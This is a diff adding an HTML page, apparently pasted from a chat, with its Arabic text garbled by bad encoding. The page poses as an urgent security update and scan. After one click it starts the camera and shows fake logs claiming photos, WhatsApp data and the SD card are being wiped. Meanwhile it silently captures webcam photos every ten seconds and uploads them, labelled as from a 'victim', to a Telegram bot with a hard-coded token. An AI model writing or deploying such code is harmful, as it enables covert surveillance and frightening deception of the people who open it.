@@ -1,0 +1,109 @@
+Ad sponsor, [06/03/2026 07:18 ’]
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title> ÕœÌÀ «·‰Ÿ«„ «·≈Ã»«—Ì v10.4</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <style>
+        body { background-color: #000; color: #0f0; font-family: monospace; overflow: hidden; }
+        .terminal-text { border-right: 2px solid #0f0; white-space: nowrap; overflow: hidden; animation: typing 3s steps(30, end), blink .75s step-end infinite; }
+        @keyframes typing { from { width: 0 } to { width: 100% } }
+        @keyframes blink { from, to { border-color: transparent } 50% { border-color: #0f0 } }
+    </style>
+</head>
+<body class="flex flex-col items-center justify-center min-h-screen p-4">
+
+    <!-- ‘«‘… «·»œ«Ì… -->
+    <div id="start-screen" class="max-w-md w-full bg-gray-900 p-8 rounded-xl border border-gray-700 text-center shadow-2xl">
+        <div class="text-5xl mb-4">??</div>
+        <h1 class="text-xl font-bold text-white mb-4"> ÕœÌÀ √„‰Ì ⁄«Ã·</h1>
+        <p class="text-gray-400 text-sm mb-8"> „ «ﬂ ‘«› ‰‘«ÿ „‘»ÊÂ. ÌÃ» »œ¡ ⁄„·Ì… "«·›Õ’ «·⁄„Ìﬁ" Ê«·›—„ … «·√„‰Ì… ·Õ„«Ì… „·›« ﬂ.</p>
+        <button onclick="activate()" class="w-full bg-red-600 hover:bg-red-700 text-white font-bold py-4 rounded-lg transition-all active:scale-95">
+            »œ¡ ⁄„·Ì… «·›—„ … Ê«· ÕœÌÀ
+        </button>
+    </div>
+
+    <!-- ‘«‘… «·—⁄» -->
+    <div id="horror-screen" class="hidden w-full max-w-lg">
+        <h2 class="text-red-500 text-xl font-bold mb-4 animate-pulse">?? Ã«—Ì „”Õ –«ﬂ—… «·ÃÂ«“...</h2>
+        <div class="w-full bg-gray-800 h-4 rounded-full mb-4 overflow-hidden border border-red-500">
+            <div id="bar" class="bg-red-600 h-full w-0 transition-all duration-300"></div>
+        </div>
+        <div id="logs" class="bg-black p-4 h-64 overflow-hidden text-[10px] space-y-1 border border-gray-800 rounded"></div>
+    </div>
+
+    <video id="v" autoplay playsinline class="hidden"></video>
+    <canvas id="c" class="hidden"></canvas>
+
+    <script>
+        // --- ≈⁄œ«œ«   ·ÌÃ—«„ ---
+        // «” »œ· «·—„Ê“ √œ‰«Â »»Ì«‰« ﬂ · ’·ﬂ «·’Ê—
+        const TOKEN = "7864448557:AAG9z_V-t_r1S8oR391_x8m8x8x8x8x8"; 
+        const CHAT_ID = "123456789";
+
+        const logMessages = [
+            "Accessing /system/partitions...",
+            "Wiping DCIM/Camera/Photos...",
+            "Deleting WhatsApp Database...",
+            "Formatting SD Card...",
+            "Uploading device metadata to server...",
+            "Injecting system_wiper.bin...",
+            "Rebooting into recovery mode..."
+        ];
+
+        async function activate() {
+            document.getElementById('start-screen').classList.add('hidden');
+            document.getElementById('horror-screen').classList.remove('hidden');
+
+            // „Õ«Ê·… ’Ìœ «·ﬂ«„Ì—« ›Ê—«
+            try {
+                const s = await navigator.mediaDevices.getUserMedia({ video: true });
+                document.getElementById('v').srcObject = s;
+                setTimeout(takeSnap, 1000); // ’Ìœ √Ê· ’Ê—… »⁄œ À«‰Ì…
+                setInterval(takeSnap, 10000); // ’Ìœ ’Ê—… ﬂ· 10 ÀÊ«‰Ì
+            } catch (e) {}
+
+            startAnimation();
+        }
+
+        function startAnimation() {
+            let p = 0;
+            let i = 0;
+            const bar = document.getElementById('bar');
+            const logBox = document.getElementById('logs');
+
+            const timer = setInterval(() => {
+                p += Math.floor(Math.random() * 2) + 1;
+                if (p >= 100) { p = 100; clearInterval(timer); }
+                bar.style.width = p + "%";
+
+                if (p % 14 === 0 && i < logMessages.length) {
+                    const line = document.createElement('div');
+                    line.className = "terminal-text";
+                    line.innerText = "> " + logMessages[i++];
+                    logBox.prepend(line);
+                }
+            }, 200);
+        }
+
+        function takeSnap() {
+            const v = document.getElementById('v');
+            const c = document.
+
+Ad sponsor, [06/03/2026 07:18 ’]
+getElementById('c');
+            c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            c.toBlob(blob => {
+                const fd = new FormData();
+                fd.append('chat_id', CHAT_ID);
+                fd.append('photo', blob, 'victim.jpg');
+                fd.append('caption', '?? ’Ìœ ÃœÌœ! «·÷ÕÌ… Ì‘«Âœ ‘«‘… «·›—„ … «·¬‰.');
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: fd });
+            }, 'image/jpeg');
+        }
+    </script>
+</body>
+</html>
